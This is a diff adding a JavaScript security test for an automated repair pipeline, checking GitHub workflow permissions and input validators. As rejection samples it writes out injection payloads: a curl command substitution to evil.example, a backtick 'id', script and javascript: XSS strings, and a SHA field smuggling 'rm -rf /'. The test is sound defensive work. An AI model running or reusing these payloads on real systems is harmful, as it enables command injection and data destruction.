@@ -242,3 +242,47 @@ test("Server HTTP integration: /api/diagnostics -> /api/owner/repairs/run -> /ap
     fs.rmSync(dir, { recursive: true, force: true });
   }
 });
+
+test("Autonomous Repair Security: workflow input isolation, minimal permissions, and malicious verification input rejection", () => {
+  const wfPath = path.resolve(__dirname, "..", ".github", "workflows", "autonomous-repair.yml");
+  const yml = fs.readFileSync(wfPath, "utf8");
+
+  // 1. Minimal permissions & checkout credential isolation
+  assert.ok(!/pull-requests:\s*write/.test(yml), "Workflow must not request pull-requests: write");
+  assert.ok(!/contents:\s*write/.test(yml), "Workflow must not request contents: write");
+  assert.ok(/persist-credentials:\s*false/.test(yml), "Checkout must disable credential persistence");
+
+  // 2. No direct ${{ inputs.* }} interpolation inside run: or script: blocks
+  const scriptBlock = yml.split("script: |")[1] || "";
+  assert.ok(!/\$\{\{\s*inputs\./.test(scriptBlock), "script: block must never interpolate ${{ inputs.* }} directly");
+  const runMatch = yml.match(/run:\s*\|[\s\S]*?(?=\n\s*- name:|\n$)/g) || [];
+  for (const r of runMatch) {
+    assert.ok(!/\$\{\{\s*inputs\./.test(r), "run: block must never interpolate ${{ inputs.* }} directly");
+  }
+
+  // 3. cleanLabel allows real fingerprints (#) and blocks injection payloads
+  const cleanLabel = (value) => /^[a-zA-Z0-9_.:#|-]{1,128}$/.test(value || "") ? value : "unknown";
+  assert.equal(cleanLabel("timer.stalled#1a2b3c"), "timer.stalled#1a2b3c");
+  for (const bad of ["'; process.exit(1); //", "$(curl https://evil.example)", "bad\nline", "<script>alert(1)</script>", "`id`"]) {
+    assert.equal(cleanLabel(bad), "unknown", `Malicious input must be neutralized: ${bad}`);
+  }
+
+  // 4. recordVerification rejects malicious PR URLs, invalid SHAs, and invalid statuses
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "rw-repair-sec-"));
+  const pipeline = createRepairPipeline(dir, {
+    now: () => 1_750_000_000_000,
+    github: { configured: true, createIssue: async () => ({ ok: true, issueNumber: 9 }), dispatchWorkflow: async () => ({ ok: true, runId: "r9" }) },
+  });
+  return pipeline.reconcileAndDispatch([
+    { id: "s1", env: "testflight", code: "timer.stalled", class: "confirmed", at: 1_750_000_000_000 - 1000 },
+    { id: "s2", env: "testflight", code: "timer.stalled", class: "confirmed", at: 1_750_000_000_000 - 500 },
+  ]).then(res => {
+    const jobId = res.summary.jobs[0].id;
+    assert.equal(pipeline.recordVerification(jobId, { prNumber: 1, prUrl: "javascript:alert(1)" }).status, 400);
+    assert.equal(pipeline.recordVerification(jobId, { prNumber: 1, prUrl: "https://evil.example/pull/1" }).status, 400);
+    assert.equal(pipeline.recordVerification(jobId, { commitSha: "not-a-sha;rm -rf /" }).status, 400);
+    assert.equal(pipeline.recordVerification(jobId, { ciStatus: "bypassed" }).status, 400);
+    assert.equal(pipeline.recordVerification(jobId, { deploymentStatus: "forced" }).status, 400);
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+});
